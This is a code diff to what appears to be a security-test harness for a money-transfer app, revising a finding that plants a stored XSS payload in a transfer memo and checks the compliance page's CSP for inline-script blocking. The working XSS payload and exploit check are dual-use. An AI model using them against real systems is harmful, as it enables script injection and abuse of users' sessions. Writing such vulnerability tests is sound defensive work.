@@ -1,4 +1,4 @@
-import { EVIL_ORIGIN, PEOPLE, PHONES, balance, http, otpFor, sendAndConfirm, startTransfer, token } from './lib.mjs';
+import { BASE, EVIL_ORIGIN, PEOPLE, PHONES, balance, http, otpFor, sendAndConfirm, startTransfer, token } from './lib.mjs';
 
 export const findingsB = [
   {
@@ -137,13 +137,20 @@ export const findingsB = [
     },
   },
   {
-    id: 'V11', title: 'Stored XSS payload accepted in transfer memo',
+    id: 'V11', title: 'Stored XSS: memo markup reaches the compliance page unescaped',
     async run() {
+      // The memo is data and is stored verbatim in both versions; what matters is how the
+      // compliance page renders it. This check covers the server side (payload stored, CSP on the
+      // page). Execution itself is proven in the browser by chain C1 (poc/c1-setup.mjs).
       const payload = '<img src=x onerror="document.title=\'XSS-\'+document.domain">';
       const id = await startTransfer('usman', PHONES.fatima, 50, payload);
       const r = await http('GET', `/transfers/${id}`, { token: await token('usman') });
       await http('POST', `/transfers/${id}/cancel`, { token: await token('usman') });
-      return { exploited: r.body.transfer?.memo === payload, evidence: { storedMemo: r.body.transfer?.memo, note: 'Execution is shown in the browser run (C1); the API stores it verbatim.' } };
+      const page = await http('GET', BASE.replace('/api/v1', '/compliance'));
+      const csp = page.headers['content-security-policy'] ?? null;
+      const scriptSrc = csp?.split(';').find((d) => d.trim().startsWith('script-src')) ?? '';
+      const inlineBlocked = scriptSrc !== '' && !scriptSrc.includes('unsafe-inline');
+      return { exploited: r.body.transfer?.memo === payload && !inlineBlocked, evidence: { storedMemo: r.body.transfer?.memo, pageCsp: csp, note: 'Browser proof: chain C1.' } };
     },
   },
 ];
